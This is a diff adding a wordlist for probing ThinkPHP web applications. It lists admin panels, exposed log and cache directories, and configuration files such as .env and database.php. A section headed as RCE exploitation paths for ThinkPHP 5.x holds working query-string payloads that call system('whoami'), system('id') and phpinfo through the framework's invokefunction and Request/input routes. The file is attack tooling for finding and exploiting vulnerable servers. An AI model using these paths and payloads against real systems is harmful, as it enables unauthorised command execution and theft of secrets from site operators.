@@ -1,0 +1,53 @@
+# ThinkPHP 框架敏感路径字典
+
+# === 入口 ===
+index.php
+index.php/home/index/index
+index.php/admin/login/index
+index.php/admin
+public/index.php
+
+# === 后台 ===
+admin
+admin.php
+admin/login
+admin/index
+home/admin
+
+# === 日志泄露 ===
+runtime/log
+runtime/logs
+runtime/log/202
+runtime/cache
+runtime/temp
+runtime/data
+
+# === 配置文件 ===
+.env
+.env.local
+.env.production
+.env.example
+composer.json
+composer.lock
+application/database.php
+config/database.php
+config.php
+
+# === ThinkPHP框架目录 ===
+thinkphp/
+thinkphp/README.md
+thinkphp/start.php
+
+# === RCE利用路径 (TP5.x) ===
+?s=index/\think\Request/input&filter[]=system&data=whoami
+?s=index/\think\Container/invokefunction&function=call_user_func_array&vars[0]=phpinfo&vars[1][]=1
+?s=index/\think\app/invokefunction&function=call_user_func_array&vars[0]=system&vars[1][]=id
+?s=captcha
+
+# === 其他 ===
+robots.txt
+readme.md
+license.txt
+install
+install/index
+upgrade
